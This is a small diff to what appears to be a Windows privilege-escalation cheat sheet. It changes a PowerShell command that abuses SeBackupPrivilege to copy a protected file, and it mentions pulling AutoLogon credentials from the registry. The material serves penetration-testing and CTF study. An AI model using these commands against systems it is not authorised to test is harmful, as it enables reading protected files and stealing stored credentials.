@@ -203,7 +203,7 @@ Get-SeBackupPrivilege
 Retrieve sensitive files
 
 ```ps1
-Copy-FileSeBackupPrivilege C:\Users\Administrator\flag.txt C:\Users\Public\flag.txt -Overwrite
+Copy-FileSeBackupPrivilege C:\Users\<USER>\flag.txt C:\Users\<USER>\flag.txt -Overwrite
 ```
 
 Retrieve content of AutoLogon in the `HKLM\SOFTWARE` hive
